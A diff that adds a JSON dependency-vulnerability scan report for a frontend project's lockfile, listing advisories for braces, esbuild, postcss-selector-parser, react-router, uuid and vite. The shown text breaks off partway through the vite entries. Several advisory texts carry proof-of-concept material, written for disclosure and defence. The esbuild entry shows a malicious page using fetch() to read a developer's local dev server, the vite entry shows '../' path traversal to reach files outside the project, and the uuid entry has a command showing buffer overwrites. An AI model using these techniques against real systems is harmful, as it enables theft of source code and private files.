@@ -1,0 +1,2274 @@
+{
+  "results": [
+    {
+      "source": {
+        "path": "/Users/deeebb/fitlink--frontend-secaudit/package-lock.json",
+        "type": "lockfile"
+      },
+      "packages": [
+        {
+          "package": {
+            "name": "braces",
+            "version": "3.0.3",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/braces@3.0.3?source=PUBLIC_REGISTRY"
+          },
+          "dependency_groups": [
+            "dev"
+          ],
+          "groups": [
+            {
+              "ids": [
+                "GHSA-vfj7-8cjw-p6xm"
+              ],
+              "aliases": [
+                "CVE-2026-93687",
+                "GHSA-vfj7-8cjw-p6xm"
+              ],
+              "max_severity": "8.7"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-vfj7-8cjw-p6xm/GHSA-vfj7-8cjw-p6xm.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "braces",
+                    "purl": "pkg:npm/braces"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "0"
+                        },
+                        {
+                          "last_affected": "3.0.3"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-93687"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-674"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-10-02T22:36:33Z",
+                "nvd_published_at": "2026-09-18T16:17:15Z",
+                "severity": "HIGH"
+              },
+              "details": "braces through 3.0.3 contains a stack overflow vulnerability in the recursive AST walkers that lack depth guards. Attackers can supply deeply nested brace patterns under the character limit to exhaust the call stack and terminate the Node.js process with an uncaught RangeError.",
+              "id": "GHSA-vfj7-8cjw-p6xm",
+              "modified": "2026-10-02T22:45:04.328737432Z",
+              "published": "2026-09-18T18:31:41Z",
+              "references": [
+                {
+                  "type": "ADVISORY",
+                  "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-93687"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/micromatch/braces/issues/70"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/micromatch/braces"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/micromatch/braces/blob/3.0.3/lib/compile.js#L49-L53"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/micromatch/braces/blob/3.0.3/lib/expand.js#L102-L105"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/micromatch/braces/blob/3.0.3/lib/parse.js#L38-L40"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://www.vulncheck.com/advisories/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+                  "type": "CVSS_V3"
+                },
+                {
+                  "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
+                  "type": "CVSS_V4"
+                }
+              ],
+              "summary": "braces vulnerable to stack-exhaustion denial of service through deeply nested patterns"
+            }
+          ]
+        },
+        {
+          "package": {
+            "name": "esbuild",
+            "version": "0.21.5",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/esbuild@0.21.5?source=PUBLIC_REGISTRY"
+          },
+          "dependency_groups": [
+            "dev"
+          ],
+          "groups": [
+            {
+              "ids": [
+                "GHSA-67mh-4wv8-2f99"
+              ],
+              "aliases": [
+                "GHSA-67mh-4wv8-2f99"
+              ],
+              "max_severity": "5.3"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "last_known_affected_version_range": "\u003c= 0.24.2",
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/02/GHSA-67mh-4wv8-2f99/GHSA-67mh-4wv8-2f99.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "esbuild",
+                    "purl": "pkg:npm/esbuild"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "0"
+                        },
+                        {
+                          "fixed": "0.25.0"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-346"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2025-02-10T17:48:07Z",
+                "nvd_published_at": null,
+                "severity": "MODERATE"
+              },
+              "details": "### Summary\n\nesbuild allows any websites to send any request to the development server and read the response due to default CORS settings.\n\n### Details\n\nesbuild sets `Access-Control-Allow-Origin: *` header to all requests, including the SSE connection, which allows any websites to send any request to the development server and read the response.\n\nhttps://github.com/evanw/esbuild/blob/df815ac27b84f8b34374c9182a93c94718f8a630/pkg/api/serve_other.go#L121\nhttps://github.com/evanw/esbuild/blob/df815ac27b84f8b34374c9182a93c94718f8a630/pkg/api/serve_other.go#L363\n\n**Attack scenario**:\n\n1. The attacker serves a malicious web page (`http://malicious.example.com`).\n1. The user accesses the malicious web page.\n1. The attacker sends a `fetch('http://127.0.0.1:8000/main.js')` request by JS in that malicious web page. This request is normally blocked by same-origin policy, but that's not the case for the reasons above.\n1. The attacker gets the content of `http://127.0.0.1:8000/main.js`.\n\nIn this scenario, I assumed that the attacker knows the URL of the bundle output file name. But the attacker can also get that information by\n\n- Fetching `/index.html`: normally you have a script tag here\n- Fetching `/assets`: it's common to have a `assets` directory when you have JS files and CSS files in a different directory and the directory listing feature tells the attacker the list of files\n- Connecting `/esbuild` SSE endpoint: the SSE endpoint sends the URL path of the changed files when the file is changed (`new EventSource('/esbuild').addEventListener('change', e =\u003e console.log(e.type, e.data))`)\n- Fetching URLs in the known file: once the attacker knows one file, the attacker can know the URLs imported from that file\n\nThe scenario above fetches the compiled content, but if the victim has the source map option enabled, the attacker can also get the non-compiled content by fetching the source map file.\n\n### PoC\n\n1. Download [reproduction.zip](https://github.com/user-attachments/files/18561484/reproduction.zip)\n2. Extract it and move to that directory\n1. Run `npm i`\n1. Run `npm run watch`\n1. Run `fetch('http://127.0.0.1:8000/app.js').then(r =\u003e r.text()).then(content =\u003e console.log(content))` in a different website's dev tools.\n\n![image](https://github.com/user-attachments/assets/08fc2e4d-e1ec-44ca-b0ea-78a73c3c40e9)\n\n### Impact\n\nUsers using the serve feature may get the source code stolen by malicious websites.",
+              "id": "GHSA-67mh-4wv8-2f99",
+              "modified": "2026-09-10T03:50:22.418128505Z",
+              "published": "2025-02-10T17:48:07Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/evanw/esbuild/security/advisories/GHSA-67mh-4wv8-2f99"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/evanw/esbuild/commit/de85afd65edec9ebc44a11e245fd9e9a2e99760d"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/evanw/esbuild"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:N/A:N",
+                  "type": "CVSS_V3"
+                }
+              ],
+              "summary": "esbuild enables any website to send any requests to the development server and read the response"
+            }
+          ]
+        },
+        {
+          "package": {
+            "name": "postcss-selector-parser",
+            "version": "6.1.5",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/postcss-selector-parser@6.1.5?source=PUBLIC_REGISTRY"
+          },
+          "dependency_groups": [
+            "dev"
+          ],
+          "groups": [
+            {
+              "ids": [
+                "GHSA-rj75-hqrm-r3gf"
+              ],
+              "aliases": [
+                "CVE-2026-104844",
+                "GHSA-rj75-hqrm-r3gf"
+              ],
+              "max_severity": "5.9"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rj75-hqrm-r3gf/GHSA-rj75-hqrm-r3gf.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "postcss-selector-parser",
+                    "purl": "pkg:npm/postcss-selector-parser"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "0"
+                        },
+                        {
+                          "fixed": "7.1.6"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-104844"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-400",
+                  "CWE-407"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-10-05T22:53:54Z",
+                "nvd_published_at": "2026-10-02T16:16:46Z",
+                "severity": "MODERATE"
+              },
+              "details": "### Impact\n\n`.` and `#` are not word delimiters in the tokenizer, so a flat selector such as\n`.a.a.a...` reaches `splitWord()` as a single word token carrying n class or id\nindexes. Three passes scanned those index arrays linearly for every index,\nmaking the parse O(n^2) in the number of indexes rather than in input length:\n`uniqs()`, the `indices.forEach` loop, and the Sass-interpolation filter.\nParsing a 400 KB flat selector took ~34 s on a modern laptop, fully occupying a\nsingle thread. A benign selector of identical byte size parses in tens of\nmilliseconds, so the cost is driven by the index count, not the input size.\nThe nesting depth of such a selector is 0, so the `maxNestingDepth` guard added\nin 7.1.3 offers no protection.\n\nReachability is deployment dependent. Only consumers that parse untrusted,\nattacker-supplied selectors synchronously in a request path are exposed, for\nexample CSS sanitizers, CSS-in-JS services and online playgrounds. Ordinary\nbuild-time use on trusted sources is not affected.\n\n### Patches\n\nFixed in 7.1.6. The three passes now use Set membership tests, making parsing\nlinear in the number of indexes. There is no behaviour change: parsing is\nbyte-identical on a differential corpus of 8413 selectors.\n\n### Workarounds\n\nCap the size of selectors accepted from untrusted sources before parsing.",
+              "id": "GHSA-rj75-hqrm-r3gf",
+              "modified": "2026-10-05T23:00:05.308008424Z",
+              "published": "2026-10-05T22:53:54Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/postcss/postcss-selector-parser/security/advisories/GHSA-rj75-hqrm-r3gf"
+                },
+                {
+                  "type": "ADVISORY",
+                  "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-104844"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/postcss/postcss-selector-parser/commit/62b191792df0a0bc56062e5a875bc74aae2a51cd"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/postcss/postcss-selector-parser"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/postcss/postcss-selector-parser/releases/tag/7.1.6"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+                  "type": "CVSS_V3"
+                }
+              ],
+              "summary": "PostCSS: Quadratic complexity in flat selector parsing allows CPU exhaustion"
+            }
+          ]
+        },
+        {
+          "package": {
+            "name": "react-router",
+            "version": "6.30.6",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/react-router@6.30.6?source=PUBLIC_REGISTRY"
+          },
+          "groups": [
+            {
+              "ids": [
+                "GHSA-337j-9hxr-rhxg"
+              ],
+              "aliases": [
+                "CVE-2026-53666",
+                "GHSA-337j-9hxr-rhxg"
+              ],
+              "max_severity": "6.1"
+            },
+            {
+              "ids": [
+                "GHSA-wrjc-x8rr-h8h6"
+              ],
+              "aliases": [
+                "CVE-2026-53669",
+                "GHSA-wrjc-x8rr-h8h6"
+              ],
+              "max_severity": "5.1"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/07/GHSA-337j-9hxr-rhxg/GHSA-337j-9hxr-rhxg.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "react-router",
+                    "purl": "pkg:npm/react-router"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "6.4.0"
+                        },
+                        {
+                          "fixed": "7.18.0"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-53666"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-470"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-07-23T19:34:14Z",
+                "nvd_published_at": null,
+                "severity": "MODERATE"
+              },
+              "details": "If application code allows attacker supplied input to overwrite certain aspects of errors caught by the SSR process, then it was possible for attacker to trigger unexpected constructor execution on the client which would trigger outbound network traffic.  This is only possible with very specific (and unlikely) application layer code.\n\n\u003e [!NOTE]\n\u003e This does not impact your application if you are using Declarative Mode.  This only impacts Framework Mode and Data Mode applications doing manual SSR/hydration",
+              "id": "GHSA-337j-9hxr-rhxg",
+              "modified": "2026-09-10T03:50:51.309163082Z",
+              "published": "2026-07-23T19:34:14Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/security/advisories/GHSA-337j-9hxr-rhxg"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/pull/15175"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/commit/9d22943fd46c8ae4b08236425fa3549e10e9ad1a"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/remix-run/react-router"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/blob/main/CHANGELOG.md#v7180"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/releases/tag/react-router@7.18.0"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+                  "type": "CVSS_V3"
+                }
+              ],
+              "summary": "React Router: Arbitrary Constructor Injection via deserializeErrors() in React Router SSR Hydration"
+            },
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/07/GHSA-wrjc-x8rr-h8h6/GHSA-wrjc-x8rr-h8h6.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "react-router",
+                    "purl": "pkg:npm/react-router"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "6.0.0"
+                        },
+                        {
+                          "fixed": "7.18.0"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-53669"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-601"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-07-23T19:38:28Z",
+                "nvd_published_at": null,
+                "severity": "MODERATE"
+              },
+              "details": "This is a follow up to [CVE-2025-68470](https://github.com/remix-run/react-router/security/advisories/GHSA-9jcx-v3wj-wh4m).  React Router was alerted to certain scenarios in which the fix there was incomplete so there still existed some scenarios where attacker supplied paths passed to navigation mechanisms could result in unexpected external navigations.",
+              "id": "GHSA-wrjc-x8rr-h8h6",
+              "modified": "2026-09-10T03:51:12.418370518Z",
+              "published": "2026-07-23T19:38:28Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/security/advisories/GHSA-wrjc-x8rr-h8h6"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/pull/15176"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/remix-run/react-router"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/blob/main/CHANGELOG.md#v7180"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/remix-run/react-router/releases/tag/react-router@7.18.0"
+                },
+                {
+                  "type": "WEB",
+                  "url": "http://github.com/remix-run/react-router/pull/15176"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:N/VI:L/VA:N/SC:L/SI:L/SA:N",
+                  "type": "CVSS_V4"
+                }
+              ],
+              "summary": "React Router: Open redirect via backslash in \u003cLink\u003e and useNavigate (CVE-2025-68470 bypass)"
+            }
+          ]
+        },
+        {
+          "package": {
+            "name": "uuid",
+            "version": "7.0.3",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/uuid@7.0.3?source=PUBLIC_REGISTRY"
+          },
+          "dependency_groups": [
+            "dev"
+          ],
+          "groups": [
+            {
+              "ids": [
+                "GHSA-w5hq-g745-h8pq"
+              ],
+              "aliases": [
+                "CVE-2026-41907",
+                "CVE-2026-41988",
+                "GHSA-w5hq-g745-h8pq"
+              ],
+              "max_severity": "7.5"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-w5hq-g745-h8pq/GHSA-w5hq-g745-h8pq.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "uuid",
+                    "purl": "pkg:npm/uuid"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "0"
+                        },
+                        {
+                          "fixed": "11.1.1"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                },
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-w5hq-g745-h8pq/GHSA-w5hq-g745-h8pq.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "uuid",
+                    "purl": "pkg:npm/uuid"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "12.0.0"
+                        },
+                        {
+                          "fixed": "12.0.1"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                },
+                {
+                  "database_specific": {
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-w5hq-g745-h8pq/GHSA-w5hq-g745-h8pq.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "uuid",
+                    "purl": "pkg:npm/uuid"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "13.0.0"
+                        },
+                        {
+                          "fixed": "13.0.1"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-41907",
+                "CVE-2026-41988"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-1285",
+                  "CWE-787"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-04-22T20:53:24Z",
+                "nvd_published_at": "2026-04-24T19:17:14Z",
+                "severity": "MODERATE"
+              },
+              "details": "### Summary\n\nThe `v3()`, `v5()`, and `v6()` [API methods](https://github.com/uuidjs/uuid#api-summary) (not `uuid` release versions) accept external output buffers but do not reject out-of-range writes (small `buf` or large `offset`).  \nBy contrast, `v4()`, `v1()`, and `v7()` API methods explicitly throw `RangeError` on invalid bounds.\n\nThis inconsistency allows **silent partial writes** into caller-provided buffers.\n\n\n### Affected code\n\n- `src/v35.ts` (`v3()`/`v5()` path) writes `buf[offset + i]` without bounds validation.\n- `src/v6.ts` writes `buf[offset + i]` without bounds validation.\n\n### Reproducible PoC\n\n```bash\ncd /home/StrawHat/uuid\nnpm ci\nnpm run build\n\nnode --input-type=module -e \"\nimport {v4,v5,v6} from './dist-node/index.js';\nconst ns='6ba7b810-9dad-11d1-80b4-00c04fd430c8';\nfor (const [name,fn] of [\n  ['v4()',()=\u003ev4({},new Uint8Array(8),4)],\n  ['v5()',()=\u003ev5('x',ns,new Uint8Array(8),4)],\n  ['v6()',()=\u003ev6({},new Uint8Array(8),4)],\n]) {\n  try { fn(); console.log(name,'NO_THROW'); }\n  catch(e){ console.log(name,'THREW',e.name); }\n}\"\n```\n\nObserved:\n\n- `v4() THREW RangeError`\n- `v5() NO_THROW`\n- `v6() NO_THROW`\n\nExample partial overwrite evidence captured during audit:\n\n```text\nsame true buf [\n  170, 170, 170, 170,\n   75, 224, 100,  63\n]\nv6 [\n  187, 187, 187, 187,\n   31,  19, 185,  64\n]\n```\n\n### Security impact\n\n- **Primary**: integrity/robustness issue (silent partial output).\n- If an application assumes full UUID writes into preallocated buffers, this can produce malformed/truncated/partially stale identifiers without error.\n- In systems where caller-controlled offsets/buffer sizes are exposed indirectly, this may become a security-relevant logic flaw.\n\n### Suggested fix\n\nAdd the same guard used by `v4()`/`v1()`/`v7()`:\n\n```ts\nif (offset \u003c 0 || offset + 16 \u003e buf.length) {\n  throw new RangeError(`UUID byte range ${offset}:${offset + 15} is out of buffer bounds`);\n}\n```\n\nApply to:\n\n- `src/v35.ts` (covers `v3()` and `v5()`)\n- `src/v6.ts`",
+              "id": "GHSA-w5hq-g745-h8pq",
+              "modified": "2026-09-10T03:51:03.663336650Z",
+              "published": "2026-04-22T20:53:24Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/security/advisories/GHSA-w5hq-g745-h8pq"
+                },
+                {
+                  "type": "ADVISORY",
+                  "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-41907"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/commit/32389c887c9e75f90442ee4cc95bbab0c4e8346e"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/commit/3d2c5b0342f0fcb52a5ac681c3d47c13e7444b34"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/commit/3d61d6ac1f782cf6b1dd8661c60f11722cd49a0d"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/commit/9d27ddf7046ce496ef39569ff84d948eeff9cb2a"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/uuidjs/uuid"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/releases/tag/v11.1.1"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/releases/tag/v12.0.1"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/releases/tag/v13.0.1"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/uuidjs/uuid/releases/tag/v14.0.0"
+                }
+              ],
+              "schema_version": "1.9.0",
+              "severity": [
+                {
+                  "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+                  "type": "CVSS_V3"
+                },
+                {
+                  "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:L/VA:N/SC:N/SI:N/SA:N",
+                  "type": "CVSS_V4"
+                }
+              ],
+              "summary": "uuid: Missing buffer bounds check in v3/v5/v6 when buf is provided"
+            }
+          ]
+        },
+        {
+          "package": {
+            "name": "vite",
+            "version": "5.4.21",
+            "ecosystem": "npm",
+            "purl": "pkg:npm/vite@5.4.21?source=PUBLIC_REGISTRY"
+          },
+          "dependency_groups": [
+            "dev"
+          ],
+          "groups": [
+            {
+              "ids": [
+                "GHSA-4w7w-66w2-5vf9"
+              ],
+              "aliases": [
+                "CVE-2026-39365",
+                "GHSA-4w7w-66w2-5vf9"
+              ],
+              "max_severity": "6.3"
+            },
+            {
+              "ids": [
+                "GHSA-587h-7wmj-h5pm"
+              ],
+              "aliases": [
+                "CVE-2026-112942",
+                "GHSA-587h-7wmj-h5pm"
+              ],
+              "max_severity": "7.5"
+            },
+            {
+              "ids": [
+                "GHSA-698v-4r3x-3vcv"
+              ],
+              "aliases": [
+                "CVE-2026-112943",
+                "GHSA-698v-4r3x-3vcv"
+              ],
+              "max_severity": "6.3"
+            },
+            {
+              "ids": [
+                "GHSA-9jrq-w75r-8gcw"
+              ],
+              "aliases": [
+                "CVE-2026-112945",
+                "GHSA-9jrq-w75r-8gcw"
+              ],
+              "max_severity": "2.1"
+            },
+            {
+              "ids": [
+                "GHSA-fx2h-pf6j-xcff"
+              ],
+              "aliases": [
+                "CVE-2026-53571",
+                "GHSA-fx2h-pf6j-xcff"
+              ],
+              "max_severity": "8.2"
+            },
+            {
+              "ids": [
+                "GHSA-r825-w8mm-5pxw"
+              ],
+              "aliases": [
+                "CVE-2026-112944",
+                "GHSA-r825-w8mm-5pxw"
+              ],
+              "max_severity": "6.3"
+            },
+            {
+              "ids": [
+                "GHSA-rq7h-c2jc-7f22"
+              ],
+              "aliases": [
+                "CVE-2026-112946",
+                "GHSA-rq7h-c2jc-7f22"
+              ],
+              "max_severity": "6.3"
+            },
+            {
+              "ids": [
+                "GHSA-v6wh-96g9-6wx3"
+              ],
+              "aliases": [
+                "CVE-2026-53632",
+                "GHSA-v6wh-96g9-6wx3"
+              ],
+              "max_severity": "5.5"
+            }
+          ],
+          "vulnerabilities": [
+            {
+              "affected": [
+                {
+                  "database_specific": {
+                    "last_known_affected_version_range": "\u003c= 8.0.4",
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-4w7w-66w2-5vf9/GHSA-4w7w-66w2-5vf9.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "vite",
+                    "purl": "pkg:npm/vite"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "8.0.0"
+                        },
+                        {
+                          "fixed": "8.0.5"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                },
+                {
+                  "database_specific": {
+                    "last_known_affected_version_range": "\u003c= 7.3.1",
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-4w7w-66w2-5vf9/GHSA-4w7w-66w2-5vf9.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "vite",
+                    "purl": "pkg:npm/vite"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "7.0.0"
+                        },
+                        {
+                          "fixed": "7.3.2"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                },
+                {
+                  "database_specific": {
+                    "last_known_affected_version_range": "\u003c= 6.4.1",
+                    "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-4w7w-66w2-5vf9/GHSA-4w7w-66w2-5vf9.json"
+                  },
+                  "package": {
+                    "ecosystem": "npm",
+                    "name": "vite",
+                    "purl": "pkg:npm/vite"
+                  },
+                  "ranges": [
+                    {
+                      "events": [
+                        {
+                          "introduced": "0"
+                        },
+                        {
+                          "fixed": "6.4.2"
+                        }
+                      ],
+                      "type": "SEMVER"
+                    }
+                  ]
+                }
+              ],
+              "aliases": [
+                "CVE-2026-39365"
+              ],
+              "database_specific": {
+                "cwe_ids": [
+                  "CWE-200",
+                  "CWE-22"
+                ],
+                "github_reviewed": true,
+                "github_reviewed_at": "2026-04-06T18:03:46Z",
+                "nvd_published_at": "2026-04-07T20:16:30Z",
+                "severity": "MODERATE"
+              },
+              "details": "### Summary\n\nAny files ending with `.map` even out side the project can be returned to the browser.\n\n### Impact\n\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n- have a sensitive content in files ending with `.map` and the path is predictable\n\n### Details\n\nIn Vite v7.3.1, the dev server’s handling of `.map` requests for optimized dependencies resolves file paths and calls `readFile` without restricting `../` segments in the URL. As a result, it is possible to bypass the [`server.fs.strict`](https://vite.dev/config/server-options#server-fs-strict) allow list and retrieve `.map` files located outside the project root, provided they can be parsed as valid source map JSON.\n\n### PoC\n1. Create a minimal PoC sourcemap outside the project root\n    ```bash\n    cat \u003e /tmp/poc.map \u003c\u003c'EOF'\n    {\"version\":3,\"file\":\"x.js\",\"sources\":[],\"names\":[],\"mappings\":\"\"}\n    EOF\n    ```\n2. Start the Vite dev server (example)\n    ```bash\n    pnpm -C playground/fs-serve dev --host 127.0.0.1 --port 18080\n    ```\n3. Confirm that direct `/@fs` access is blocked by `strict` (returns 403)\n    \u003cimg width=\"4004\" height=\"1038\" alt=\"image\" src=\"https://github.com/user-attachments/assets/15a859a8-1dc6-4105-8d58-80527c0dd9ab\" /\u003e\n4. Inject `../` segments under the optimized deps `.map` URL prefix to reach `/tmp/poc.map`\n    \u003cimg width=\"2790\" height=\"846\" alt=\"image\" src=\"https://github.com/user-attachments/assets/5d02957d-2e6a-4c45-9819-3f024e0e81f2\" /\u003e",
+              "id": "GHSA-4w7w-66w2-5vf9",
+              "modified": "2026-09-10T03:50:42.779400319Z",
+              "published": "2026-04-06T18:03:46Z",
+              "references": [
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/security/advisories/GHSA-4w7w-66w2-5vf9"
+                },
+                {
+                  "type": "ADVISORY",
+                  "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-39365"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/pull/22161"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/commit/79f002f2286c03c88c7b74c511c7f9fc6dc46694"
+                },
+                {
+                  "type": "PACKAGE",
+                  "url": "https://github.com/vitejs/vite"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/releases/tag/v6.4.2"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/releases/tag/v7.3.2"
+                },
+                {
+                  "type": "WEB",
+                  "url": "https://github.com/vitejs/vite/releases/tag/v8.0.5"
